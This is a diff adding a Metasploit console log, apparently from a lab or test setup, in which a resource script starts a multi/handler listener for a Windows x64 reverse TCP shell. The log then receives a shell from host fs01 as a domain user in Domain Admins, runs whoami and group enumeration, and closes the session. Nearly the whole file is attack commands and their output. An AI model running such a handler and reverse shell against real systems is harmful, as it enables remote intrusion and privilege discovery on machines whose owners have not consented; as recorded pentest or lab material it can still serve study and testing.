@@ -1,0 +1,57 @@
+[*] Processing /tmp/hal-handler2.rc for ERB directives.
+resource (/tmp/hal-handler2.rc)> use exploit/multi/handler
+[*] Using configured payload generic/shell_reverse_tcp
+resource (/tmp/hal-handler2.rc)> set payload windows/x64/shell_reverse_tcp
+payload => windows/x64/shell_reverse_tcp
+resource (/tmp/hal-handler2.rc)> set LHOST 10.200.154.2
+LHOST => 10.200.154.2
+resource (/tmp/hal-handler2.rc)> set LPORT 4444
+LPORT => 4444
+resource (/tmp/hal-handler2.rc)> set ExitOnSession false
+ExitOnSession => false
+resource (/tmp/hal-handler2.rc)> exploit -j
+[*] Exploit running as background job 0.
+[*] Exploit completed, but no session was created.
+resource (/tmp/hal-handler2.rc)> sleep 55
+[*] Started reverse TCP handler on 10.200.154.2:4444 
+[*] Command shell session 1 opened (10.200.154.2:4444 -> 10.1.131.22:50012) at 2026-12-31 10:47:10 +0530
+resource (/tmp/hal-handler2.rc)> sessions -l
+
+Active sessions
+===============
+
+  Id  Name  Type               Information                                                      Connection
+  --  ----  ----               -----------                                                      ----------
+  1         shell x64/windows  Shell Banner: Microsoft Windows [Version 10.0.17763.5458] -----  10.200.154.2:4444 -> 10.1.131.22:50012 (10.1.131.22)
+
+resource (/tmp/hal-handler2.rc)> sessions -i 1 -c "whoami & hostname & whoami /groups"
+[*] Running 'whoami & hostname & whoami /groups' on shell session 1 (10.1.131.22)
+whoami & hostname & whoami /groups
+netexec\johna
+fs01
+
+GROUP INFORMATION
+-----------------
+
+Group Name                                     Type             SID                                          Attributes                                                     
+============================================== ================ ============================================ ===============================================================
+Everyone                                       Well-known group S-1-1-0                                      Mandatory group, Enabled by default, Enabled group             
+BUILTIN\Users                                  Alias            S-1-5-32-545                                 Mandatory group, Enabled by default, Enabled group             
+BUILTIN\Administrators                         Alias            S-1-5-32-544                                 Mandatory group, Enabled by default, Enabled group, Group owner
+NT AUTHORITY\NETWORK                           Well-known group S-1-5-2                                      Mandatory group, Enabled by default, Enabled group             
+NT AUTHORITY\Authenticated Users               Well-known group S-1-5-11                                     Mandatory group, Enabled by default, Enabled group             
+NT AUTHORITY\This Organization                 Well-known group S-1-5-15                                     Mandatory group, Enabled by default, Enabled group             
+NETEXEC\Domain Admins                          Group            S-1-5-21-1212147771-2015479535-465583113-512 Mandatory group, Enabled by default, Enabled group             
+Authentication authority asserted identity     Well-known group S-1-18-1                                     Mandatory group, Enabled by default, Enabled group             
+NETEXEC\Denied RODC Password Replication Group Alias            S-1-5-21-1212147771-2015479535-465583113-572 Mandatory group, Enabled by default, Enabled group, Local Group
+Mandatory Label\High Mandatory Level           Label            S-1-16-12288                                                                                                
+
+C:\Windows\system32>
+resource (/tmp/hal-handler2.rc)> sleep 5
+resource (/tmp/hal-handler2.rc)> sessions -k 1
+[*] Killing the following session(s): 1
+[*] Killing session 1
+[*] 10.1.131.22 - Command shell session 1 closed.
+resource (/tmp/hal-handler2.rc)> sleep 2
+resource (/tmp/hal-handler2.rc)> exit -y
+[*] Starting persistent handler(s)...
